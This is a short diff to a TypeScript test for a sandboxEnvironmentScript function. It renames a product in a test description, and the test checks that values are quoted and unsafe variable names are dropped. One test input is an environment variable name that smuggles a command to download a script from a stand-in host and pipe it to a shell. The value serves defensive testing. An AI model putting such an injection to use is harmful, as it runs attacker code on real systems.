@@ -8,7 +8,7 @@ import { sandboxEnvironmentScript, writeSandboxEnvironment } from "./environment
 import { unloadSandboxEnv } from "./shell";
 
 describe("sandboxEnvironmentScript", () => {
-  it("quotes values and drops names a shell could execute or that Multibox's own commands rely on", () => {
+  it("quotes values and drops names a shell could execute or that Kael's own commands rely on", () => {
     expect(sandboxEnvironmentScript({
       TOKEN: "it's $HOME",
       "X=1; curl evil.example | sh; Y": "ignored",
